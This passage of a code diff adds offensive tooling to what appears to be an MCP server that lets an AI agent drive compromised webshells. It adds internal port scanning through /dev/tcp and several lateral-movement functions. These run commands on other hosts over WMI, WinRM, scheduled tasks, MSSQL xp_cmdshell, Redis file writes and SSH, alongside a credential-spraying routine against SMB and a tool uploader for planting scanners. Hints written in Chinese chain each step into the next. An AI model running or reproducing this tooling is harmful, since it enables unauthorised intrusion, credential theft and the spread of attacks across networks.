+                cmd = "for h in " + hosts.replace(",", " ") + "; do for p in " + ports.replace(",", " ") + "; do (echo >/dev/tcp/$h/$p) >/dev/null 2>&1 && echo $h:$p; done; done";
+            }
+            raw = safeExec(pl, cmd, win);
+        }
+        java.util.List<String> open = new java.util.ArrayList<String>();
+        java.util.LinkedHashMap<String, java.util.List<String>> byHost = new java.util.LinkedHashMap<String, java.util.List<String>>();
+        java.util.Set<String> live = new java.util.LinkedHashSet<String>();
+        for (String line : raw.split("\n")) {
+            line = line.trim();
+            if (line.isEmpty() || line.startsWith("(")) continue;
+            int c = line.lastIndexOf(':');
+            if (c > 0 && line.indexOf(':', c + 1) < 0) {
+                String h = line.substring(0, c), p = line.substring(c + 1);
+                if (p.matches("\\d+")) {
+                    open.add(line);
+                    java.util.List<String> l = byHost.get(h);
+                    if (l == null) { l = new java.util.ArrayList<String>(); byHost.put(h, l); }
+                    l.add(p);
+                    live.add(h);
+                    continue;
+                }
+            }
+            if (line.matches("(?:\\d{1,3}\\.){3}\\d{1,3}")) live.add(line);
+        }
+        java.util.LinkedHashMap<String, Object> r = new java.util.LinkedHashMap<String, Object>();
+        r.put("hosts", hosts);
+        r.put("mode", aliveOnly ? "alive" : "tcp");
+        r.put("alive_count", live.size());
+        r.put("alive", new java.util.ArrayList<String>(live));
+        if (!aliveOnly) {
+            r.put("open_count", open.size());
+            r.put("open", byHost);
+            java.util.List<String> svc = new java.util.ArrayList<String>();
+            for (java.util.Map.Entry<String, java.util.List<String>> e : byHost.entrySet()) {
+                for (String p : e.getValue()) svc.add(e.getKey() + ":" + p + " " + portService(p));
+            }
+            r.put("services", svc);
+        }
+        if (raw.startsWith("(")) r.put("raw", raw);
+        r.put("_next", "按 services 里的协议选 pivot_exec：smb(445)/winrm(5985,5986)/ssh(22)/mssql(1433)/rdp(3389)/redis(6379)");
+        return yaml.dump(r);
+    }
+
+    private static String csv(String s) {
+        StringBuilder sb = new StringBuilder();
+        for (String p : s.split("[,\\s]+")) {
+            if (p.contains("/")) {
+                for (String ip : expandCidr(p)) { if (sb.length() > 0) sb.append(','); sb.append('\'').append(ip).append('\''); }
+            } else if (p.length() > 0) {
+                if (sb.length() > 0) sb.append(',');
+                sb.append('\'').append(p).append('\'');
+            }
+        }
+        return sb.toString();
+    }
+
+    private static java.util.List<String> expandCidr(String cidr) {
+        java.util.List<String> out = new java.util.ArrayList<String>();
+        try {
+            String[] parts = cidr.split("/");
+            String[] o = parts[0].split("\\.");
+            int base = (Integer.parseInt(o[0]) << 24) | (Integer.parseInt(o[1]) << 16) | (Integer.parseInt(o[2]) << 8) | Integer.parseInt(o[3]);
+            int bits = parts.length > 1 ? Integer.parseInt(parts[1]) : 32;
+            int size = bits == 32 ? 1 : Math.min(1 << (32 - bits), 1024);
+            for (int i = 0; i < size; i++) {
+                int ip = base + i;
+                out.add(((ip >> 24) & 255) + "." + ((ip >> 16) & 255) + "." + ((ip >> 8) & 255) + "." + (ip & 255));
+            }
+        } catch (Exception ignore) { }
+        return out;
+    }
+
+    private static String portService(String p) {
+        switch (p) {
+            case "21": return "ftp";
+            case "22": return "ssh";
+            case "23": return "telnet";
+            case "80": case "8080": case "8000": case "8888": case "9000": return "http";
+            case "139": case "445": return "smb";
+            case "135": return "rpc/wmi";
+            case "389": case "636": return "ldap";
+            case "443": case "8443": return "https";
+            case "1433": return "mssql";
+            case "1521": return "oracle";
+            case "3306": return "mysql";
+            case "3389": return "rdp";
+            case "5432": return "postgresql";
+            case "5900": return "vnc";
+            case "5985": case "5986": return "winrm";
+            case "6379": return "redis";
+            case "9200": return "elasticsearch";
+            case "27017": return "mongodb";
+            default: return "unknown";
+        }
+    }
+
+    // ---- pivot_exec: execute a command on ANOTHER host, launched from the current shell ----
+    // proto: smb (WMI Win32_Process.Create over DCOM, no file on target) | winrm (NTLM over HTTP, ps encoded)
+    //        ssh (password via plink or sshpass when available) | mssql (xp_cmdshell via sqlcmd/Invoke-SqlCmd)
+    //        redis (write cron/ssh key via redis-cli) | atexec (Task Scheduler over SMB)
+    private String pivotExec(Map<String, Object> a) {
+        if (str(a.get("shellId")) == null) throw new RuntimeException("缺少参数: shellId");
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        boolean win = isWindowsShell(pl);
+        String proto = str(a.get("proto"));
+        String host = str(a.get("host"));
+        String user = str(a.get("user"));
+        String pass = str(a.get("pass"));
+        String cmd = str(a.get("cmd"));
+        String port = str(a.get("port"));
+        String domain = str(a.get("domain"));
+        if (proto == null || host == null || cmd == null) throw new RuntimeException("缺少参数: proto/host/cmd");
+        proto = proto.toLowerCase();
+        String fullUser = (domain != null && !domain.isEmpty() ? domain + "\\" : "") + (user == null ? "administrator" : user);
+        if (pass == null) pass = "";
+        String ps;
+        String runner;
+        if (win) {
+            runner = "powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand ";
+            switch (proto) {
+                case "smb": case "wmi": {
+                    // WMI over DCOM with explicit credentials; runs as the given user on the remote host.
+                    ps = "$ErrorActionPreference='Stop';$s=ConvertTo-SecureString '" + escPs(pass) + "' -AsPlainText -Force;"
+                       + "$c=New-Object System.Management.Automation.PSCredential('" + escPs(fullUser) + "',$s);"
+                       + "$o=Invoke-WmiMethod -ComputerName " + host + " -Credential $c -Class Win32_Process -Name Create -ArgumentList ('cmd /c " + escPs(cmd) + "');"
+                       + "Start-Sleep -Seconds 2;"
+                       + "$r=Invoke-WmiMethod -ComputerName " + host + " -Credential $c -Class Win32_Process -Name Create -ArgumentList ('cmd /c " + escPs(cmd) + " > %TEMP%\\gsl5o.txt 2>&1');"
+                       + "Start-Sleep -Seconds 3;"
+                       + "$b=Get-Content -Raw -Path \\\\" + host + "\\C$\\Windows\\Temp\\gsl5o.txt -ErrorAction SilentlyContinue;"
+                       + "if(-not $b){$b=Get-Content -Raw -Path \\\\" + host + "\\C$\\Users\\Public\\gsl5o.txt -ErrorAction SilentlyContinue};"
+                       + "Remove-Item \\\\" + host + "\\C$\\Windows\\Temp\\gsl5o.txt -ErrorAction SilentlyContinue;"
+                       + "if($b){$b}else{'(exec ok, output file not readable via C$; try proto=winrm or check share)'}";
+                    break;
+                }
+                case "winrm": {
+                    String useSsl = "5986".equals(port) ? " -UseSSL" : "";
+                    String p = port == null ? "" : " -Port " + port;
+                    ps = "$ErrorActionPreference='Stop';$s=ConvertTo-SecureString '" + escPs(pass) + "' -AsPlainText -Force;"
+                       + "$c=New-Object System.Management.Automation.PSCredential('" + escPs(fullUser) + "',$s);"
+                       + "try { Invoke-Command -ComputerName " + host + p + useSsl + " -Credential $c -Authentication Negotiate -ScriptBlock { & cmd /c '" + cmd.replace("'", "''") + "' 2>&1 } }"
+                       + "catch { 'WINRM-ERR: ' + $_.Exception.Message }";
+                    break;
+                }
+                case "atexec": {
+                    // Scheduled task over SMB (needs admin share): create, run, read, delete
+                    String tn = "gsl5" + System.currentTimeMillis() % 100000;
+                    ps = "net use \\\\" + host + "\\IPC$ '" + escPs(pass) + "' /user:\"" + escPs(fullUser) + "\" 2>&1 | Out-Null;"
+                       + "$t=New-ScheduledTask -Action (New-ScheduledTaskAction -Execute 'cmd.exe' -Argument '/c " + escPs(cmd) + " > C:\\Windows\\Temp\\" + tn + ".txt 2>&1') -Principal (New-ScheduledTaskPrincipal -UserId 'SYSTEM' -RunLevel Highest);"
+                       + "Register-ScheduledTask -CimSession " + host + " -TaskName " + tn + " -InputObject $t -Force | Out-Null;"
+                       + "Start-ScheduledTask -CimSession " + host + " -TaskName " + tn + ";Start-Sleep 4;"
+                       + "$b=Get-Content -Raw -Path \\\\" + host + "\\C$\\Windows\\Temp\\" + tn + ".txt -ErrorAction SilentlyContinue;"
+                       + "Unregister-ScheduledTask -CimSession " + host + " -TaskName " + tn + " -Confirm:$false -ErrorAction SilentlyContinue;"
+                       + "Remove-Item \\\\" + host + "\\C$\\Windows\\Temp\\" + tn + ".txt -ErrorAction SilentlyContinue;"
+                       + "if($b){$b}else{'(task ran, output not retrieved)'}";
+                    break;
+                }
+                case "mssql": {
+                    String p = port == null ? "1433" : port;
+                    String db = str(a.get("database"));
+                    ps = "$cn='Server=" + host + "," + p + ";Database=" + (db == null ? "master" : db) + ";User ID=" + (user == null ? "sa" : user) + ";Password=" + escPs(pass) + ";';"
+                       + "$q=\"EXEC sp_configure 'show advanced options',1;RECONFIGURE;EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE;EXEC xp_cmdshell '\" + escPs(cmd) + \"';\";"
+                       + "$r=Invoke-Sqlcmd -ConnectionString $cn -Query $q -ErrorAction Stop; $r | ForEach-Object { $_ | Out-String }";
+                    break;
+                }
+                case "redis": {
+                    String p = port == null ? "6379" : port;
+                    ps = "$c='CONFIG SET dir C:\\\\Windows\\\\Temp';" // redis-cli may be absent; fall back to raw TCP
+                       + "$client=New-Object Net.Sockets.TcpClient('" + host + "'," + p + ");$st=$client.GetStream();$w=New-Object IO.StreamWriter($st);$w.NewLine=\"`r`n\";"
+                       + "foreach($l in @('flushall','config set dir C:/Windows/Temp','config set dbfilename gsl5.bat','set x \"\\r\\n\\r\\n" + escPs(cmd) + "\\r\\n\\r\\n\"','save')){ $w.WriteLine($l); $w.Flush(); Start-Sleep -Milliseconds 300 };"
+                       + "$client.Close();'(redis payload written; executes on next save/restart - or set dir to a UNC path with a scheduled task)'";
+                    break;
+                }
+                default:
+                    throw new RuntimeException("proto 必须是 smb|winrm|atexec|mssql|redis (Windows 跳板) 或 ssh/winrm (Linux 跳板)");
+            }
+            String raw = safeExec(pl, runner + b64Utf16(ps), win);
+            return "[pivot proto=" + proto + " host=" + host + " user=" + fullUser + "]\n" + raw;
+        }
+        // Linux jump host
+        switch (proto) {
+            case "ssh": {
+                String p = port == null ? "" : " -p " + port;
+                String u = (user == null ? "root" : user);
+                String c = "if command -v sshpass >/dev/null 2>&1; then sshpass -p '" + pass.replace("'", "'\\''") + "' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null" + p + " " + u + "@" + host + " \"" + cmd.replace("\"", "\\\"") + "\" 2>&1;"
+                         + " else echo '(sshpass missing: upload a static sshpass or use key auth via ~/.ssh)'; fi";
+                return "[pivot proto=ssh host=" + host + " user=" + u + "]\n" + safeExec(pl, c, false);
+            }
+            case "winrm": {
+                // command travels as base64 so no quote layering can break the python one-liner
+                String cb64 = java.util.Base64.getEncoder().encodeToString(cmd.getBytes(java.nio.charset.StandardCharsets.UTF_8));
+                String pySrc = "import winrm,base64;s=winrm.Session('http://" + host + ":5985/wsman',auth=(" + py(user == null ? "administrator" : user) + "," + py(pass) + "));"
+                             + "c=base64.b64decode('" + cb64 + "').decode();r=s.run_ps(c);print(r.std_out.decode(errors='ignore'));print(r.std_err.decode(errors='ignore'))";
+                String pb64 = java.util.Base64.getEncoder().encodeToString(pySrc.getBytes(java.nio.charset.StandardCharsets.UTF_8));
+                String c = "if command -v evil-winrm >/dev/null 2>&1; then echo '(use evil-winrm interactively)'; "
+                         + "elif python3 -c 'import winrm' 2>/dev/null; then echo " + pb64 + " | base64 -d | python3 - 2>&1; "
+                         + " else echo '(pywinrm missing: pip3 install pywinrm or upload a wheel)'; fi";
+                return "[pivot proto=winrm host=" + host + "]" + "\n" + safeExec(pl, c, false);
+            }
+            case "smb": case "mssql": case "redis": {
+                String c = "if command -v impacket-smbexec >/dev/null 2>&1; then impacket-smbexec -workgroup " + (domain == null ? "WORKGROUP" : domain) + " '" + (user == null ? "administrator" : user) + "':'" + pass.replace("'", "'\\''") + "'@" + host + " '" + cmd.replace("'", "'\\''") + "' 2>&1;"
+                         + " elif command -v crackmapexec >/dev/null 2>&1; then crackmapexec smb " + host + " -u '" + (user == null ? "administrator" : user) + "' -p '" + pass.replace("'", "'\\''") + "' -x '" + cmd.replace("'", "'\\''") + "' 2>&1;"
+                         + " else echo '(no impacket/cme on jump host: pivot_tool upload them)'; fi";
+                return "[pivot proto=" + proto + " host=" + host + "]\n" + safeExec(pl, c, false);
+            }
+            default:
+                throw new RuntimeException("Linux 跳板支持 proto: ssh|winrm|smb(需 impacket/cme)");
+        }
+    }
+
+    private static String py(String s) { return s == null ? "''" : "'" + s.replace("\\", "\\\\").replace("'", "\\'") + "'"; }
+
+    private static String escPs(String s) {
+        if (s == null) return "";
+        return s.replace("'", "''");
+    }
+
+    private static String b64Utf16(String s) {
+        try {
+            byte[] u = s.getBytes("UTF-16LE");
+            return javax.xml.bind.DatatypeConverter.printBase64Binary(u);
+        } catch (Exception e) {
+            return java.util.Base64.getEncoder().encodeToString(s.getBytes(java.nio.charset.StandardCharsets.UTF_16LE));
+        }
+    }
+
+    // ---- cred_spray: try user:pass pairs against many hosts via the shell (SMB probe, lockout-aware) ----
+    private String credSpray(Map<String, Object> a) {
+        if (str(a.get("shellId")) == null) throw new RuntimeException("缺少参数: shellId");
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        boolean win = isWindowsShell(pl);
+        String hosts = str(a.get("hosts"));
+        String users = str(a.get("users"));
+        String passes = str(a.get("passwords"));
+        String domain = str(a.get("domain"));
+        String delay = str(a.get("delayMs"));
+        if (hosts == null || users == null || passes == null) throw new RuntimeException("缺少参数: hosts/users/passwords (逗号分隔)");
+        if (!win) throw new RuntimeException("cred_spray 目前仅 Windows 跳板 (SMB 认证探测)");
+        String d = domain == null ? "" : domain + "\\";
+        StringBuilder ps = new StringBuilder();
+        ps.append("$ProgressPreference='SilentlyContinue';$ok=@();$lock=@();");
+        ps.append("foreach($u in @(").append(csv(users)).append(")){ foreach($p in @(").append(csv(passes)).append(")){ foreach($h in @(").append(csv(hosts)).append(")){ ");
+        ps.append("try { $null=New-Object IO.DirectoryInfo('\\\\'+$h+'\\IPC$').GetDirectories(); } catch {};");
+        // net use with explicit creds returns error code; 1326 = bad logon, 1907 = must change, 1385 = logon type denied
+        ps.append("$o = net use \\\\$h\\IPC$ $p /user:\"").append(d).append("$u\" 2>&1; $code=$LASTEXITCODE; net use \\\\$h\\IPC$ /delete 2>$null | Out-Null; ");
+        ps.append("if($code -eq 0){ $ok += \"$h $u $p\" } elseif($code -eq 1907 -or $code -eq 1385){ $lock += \"$h $u $p (code $code)\" }; ");
+        ps.append("Start-Sleep -Milliseconds ").append(delay == null ? "300" : delay).append("; } } }");
+        ps.append("'VALID:'; $ok; 'NOTABLE:'; $lock");
+        String raw = safeExec(pl, "powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand " + b64Utf16(ps.toString()), win);
+        java.util.List<String> valid = new java.util.ArrayList<String>();
+        for (String line : raw.split("\n")) {
+            String l = line.trim();
+            if (l.matches("(?:\\d{1,3}\\.){3}\\d{1,3}\\s+\\S+\\s+.*")) valid.add(l);
+        }
+        java.util.LinkedHashMap<String, Object> r = new java.util.LinkedHashMap<String, Object>();
+        r.put("hosts", hosts);
+        r.put("valid_count", valid.size());
+        r.put("valid", valid);
+        r.put("raw_tail", raw.length() > 1500 ? raw.substring(raw.length() - 1500) : raw);
+        r.put("_next", "对 valid 中的每对凭据: pivot_exec proto=winrm/smb host=<ip> user=<u> pass=<p> cmd=whoami");
+        return yaml.dump(r);
+    }
+
+    // ---- pivot_tool: deliver a local tool through the shell to the target host (no direct routing needed) ----
+    private String pivotTool(Map<String, Object> a) {
+        if (str(a.get("shellId")) == null) throw new RuntimeException("缺少参数: shellId");
+        ShellEntity sh = getShellInit(a);
+        Payload pl = sh.getPayloadModule();
+        boolean win = isWindowsShell(pl);
+        String localPath = str(a.get("localPath"));
+        String remoteDir = str(a.get("remoteDir"));
+        String run = str(a.get("run"));
+        if (localPath == null) throw new RuntimeException("缺少参数: localPath (操作机上的工具文件)");
+        java.io.File f = new java.io.File(localPath);
+        if (!f.isFile()) throw new RuntimeException("本地文件不存在: " + localPath);
+        String name = f.getName();
+        String rdir = remoteDir != null ? remoteDir : (win ? "C:\\Windows\\Temp\\" : "/tmp/");
+        String remotePath = rdir.endsWith("\\") || rdir.endsWith("/") ? rdir + name : rdir + (win ? "\\" : "/") + name;
+        byte[] data;
+        try {
+            data = java.nio.file.Files.readAllBytes(f.toPath());
+        } catch (Exception e) {
+            throw new RuntimeException("读取本地文件失败: " + e.getMessage());
+        }
+        String up;
+        try {
+            if (data.length > 1024 * 1024) {
+                int chunk = 512 * 1024;
+                for (int pos = 0; pos < data.length; pos += chunk) {
+                    byte[] part = java.util.Arrays.copyOfRange(data, pos, Math.min(data.length, pos + chunk));
+                    pl.bigFileUpload(remotePath, pos, part);
+                }
+                up = "bigFileUpload ok";
+            } else {
+                up = pl.uploadFile(remotePath, data) ? "uploadFile ok" : "uploadFile FAILED";
+            }
+        } catch (Exception e) {
+            up = "upload error: " + e.getClass().getSimpleName() + ": " + e.getMessage();
+        }
+        java.util.LinkedHashMap<String, Object> r = new java.util.LinkedHashMap<String, Object>();
+        r.put("local", localPath);
+        r.put("size", data.length);
+        r.put("remote", remotePath);
+        r.put("result", up);
+        if (win) r.put("unblock_hint", "powershell -c \"Unblock-File '" + remotePath + "'\"  (标记来自网络时会拒绝执行)");
+        r.put("run_template", run != null ? run.replace("{file}", remotePath) : (win ? "cmd /c \"" + remotePath + "\"" : "chmod +x '" + remotePath + "' && '" + remotePath + "'"));
+        r.put("_next", "shell_exec command=<run_template>; fscan 例: {file} -h 10.0.0.0/24 -o result.txt 然后看 C:\\Windows\\Temp\\result.txt");
+        return yaml.dump(r);
+    }
+
+    // ==================== ASYNC TASKS (2026-11-26) ====================
+
+    private static final java.util.Map<String, McpTask> MCP_TASKS = new java.util.concurrent.ConcurrentHashMap<String, McpTask>();
+
+    private static class McpTask {
+        final String id;
+        final String tool;
+        final long startedAt = System.currentTimeMillis();
+        volatile String status = "running";
+        volatile String result;
+        volatile Thread thread;
+        McpTask(String id, String tool) { this.id = id; this.tool = tool; }
+    }
+
+    @SuppressWarnings("unchecked")
+    private String taskStart(final Map<String, Object> a) {
+        final String tool = str(a.get("tool"));
+        if (tool == null) throw new RuntimeException("缺少参数: tool");
+        if (tool.startsWith("mcp_task_")) throw new RuntimeException("异步任务工具不可嵌套");
+        if (MCP_TASKS.size() >= 32) throw new RuntimeException("活跃任务过多(>32), 请先等待/清理");
+        final Map<String, Object> args = a.get("args") instanceof Map
+                ? (Map<String, Object>) a.get("args") : new java.util.HashMap<String, Object>();
+        final String id = UUID.randomUUID().toString().substring(0, 8);
+        final McpTask t = new McpTask(id, tool);
+        Thread th = new Thread(new Runnable() {
+            public void run() {
+                try {
+                    t.result = executeToolByName(tool, args);
+                    t.status = "done";
+                } catch (InterruptedException ie) {
+                    t.status = "cancelled";
+                    t.result = "已中断";
+                } catch (Throwable e) {
+                    t.status = "error";
+                    t.result = e.getClass().getSimpleName() + ": " + e.getMessage();
+                }
+            }
+        }, "mcp-task-" + id);
+        t.thread = th;
+        th.setDaemon(true);
+        th.start();
+        MCP_TASKS.put(id, t);
+        return "taskId=" + id + " status=running tool=" + tool + " (用 mcp_task_poll 查询, mcp_task_cancel 取消)";
+    }
+
+    private String taskPoll(Map<String, Object> a) {
+        McpTask t = MCP_TASKS.get(str(a.get("taskId")));
+        if (t == null) throw new RuntimeException("未找到任务");
+        long elapsed = System.currentTimeMillis() - t.startedAt;
+        if ("running".equals(t.status)) return "taskId=" + t.id + " status=running elapsedMs=" + elapsed;
+        return "taskId=" + t.id + " status=" + t.status + " elapsedMs=" + elapsed + "\n--- result ---\n" + t.result;
+    }
+
+    private String taskList(Map<String, Object> a) {
+        if (MCP_TASKS.isEmpty()) return "(无任务)";
+        StringBuilder sb = new StringBuilder();
+        for (McpTask t : MCP_TASKS.values()) {
+            sb.append(t.id).append("  ").append(t.status).append("  ")
+              .append(System.currentTimeMillis() - t.startedAt).append("ms  ").append(t.tool).append('\n');
+        }
+        return sb.toString().trim();
+    }
+
+    private String taskCancel(Map<String, Object> a) {
+        McpTask t = MCP_TASKS.get(str(a.get("taskId")));
+        if (t == null) throw new RuntimeException("未找到任务");
+        if (!"running".equals(t.status)) return "taskId=" + t.id + " 状态已是 " + t.status;
+        if (t.thread != null) t.thread.interrupt();
+        return "taskId=" + t.id + " 已发送中断 (协作式取消: 等待/扫描循环处生效)";
+    }
+
+    // ==================== STREAMABLE HTTP (/mcp, 2026-11-26) ====================
+    // Single-endpoint JSON-RPC for modern MCP clients. POST returns application/json
+    // (or one SSE event when the client asks for text/event-stream); notifications
+    // get 202; GET opens an SSE keep-alive stream; DELETE terminates a session.
+
+    class StreamableHandler implements HttpHandler {
+        public void handle(HttpExchange ex) throws IOException {
+            String method = ex.getRequestMethod();
+            if ("OPTIONS".equalsIgnoreCase(method)) {
+                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
+                ex.getResponseHeaders().set("Access-Control-Allow-Methods", "POST, GET, DELETE, OPTIONS");
+                ex.getResponseHeaders().set("Access-Control-Allow-Headers", "Content-Type, Authorization, X-MCP-Token, Mcp-Session-Id");
+                ex.sendResponseHeaders(204, -1);
+                return;
+            }
+            if (!requireAuth(ex)) return;
+            if ("POST".equalsIgnoreCase(method)) {
+                byte[] bodyBytes = functions.readInputStream(ex.getRequestBody());
+                String body = new String(bodyBytes, StandardCharsets.UTF_8);
+                Map<String, Object> req;
+                try {
+                    req = yaml.load(body);
+                } catch (Exception e) {
+                    sendJson(ex, 400, j("jsonrpc", "2.0", "id", null, "error", m("code", -32700, "message", "parse error: " + e.getMessage())));
+                    return;
+                }
+                if (req == null || req.get("method") == null) {
+                    sendJson(ex, 400, j("jsonrpc", "2.0", "id", null, "error", m("code", -32600, "message", "invalid request")));
+                    return;
+                }
+                String m = (String) req.get("method");
+                Object id = req.get("id");
+                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
+                if (id == null) { // notification
+                    ex.sendResponseHeaders(202, -1);
+                    return;
+                }
+                String result = dispatch(m, req.get("params"), id);
+                if ("initialize".equals(m)) {
+                    ex.getResponseHeaders().set("Mcp-Session-Id", UUID.randomUUID().toString());
+                }
+                String accept = ex.getRequestHeaders().getFirst("Accept");
+                if (accept != null && accept.contains("text/event-stream")) {
+                    byte[] b = ("event: message\ndata: " + result + "\n\n").getBytes(StandardCharsets.UTF_8);
+                    ex.getResponseHeaders().set("Content-Type", "text/event-stream");
+                    ex.sendResponseHeaders(200, b.length);
+                    ex.getResponseBody().write(b);
+                    ex.close();
+                } else {
+                    sendJson(ex, 200, result);
+                }
+                return;
+            }
+            if ("GET".equalsIgnoreCase(method)) {
+                String accept = ex.getRequestHeaders().getFirst("Accept");
+                if (accept != null && accept.contains("text/event-stream")) {
+                    ex.getResponseHeaders().set("Content-Type", "text/event-stream");
+                    ex.getResponseHeaders().set("Cache-Control", "no-cache");
+                    ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
+                    ex.sendResponseHeaders(200, 0);
+                    try {
+                        while (running) {
+                            Thread.sleep(15000);
+                            writeSse(ex, ": ping\n\n");
+                        }
+                    } catch (Exception ignored) { }
+                    return;
+                }
+                sendJson(ex, 405, j("error", "GET requires Accept: text/event-stream"));
+                return;
+            }
+            if ("DELETE".equalsIgnoreCase(method)) {
+                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
+                ex.sendResponseHeaders(200, -1);
+                return;
+            }
+            sendJson(ex, 405, j("error", "method not allowed"));
+        }
+    }
+
     private static void sendJson(HttpExchange ex, int code, String json) throws IOException {
         byte[] bytes = json.getBytes(StandardCharsets.UTF_8);
         ex.getResponseHeaders().set("Content-Type", "application/json; charset=utf-8");
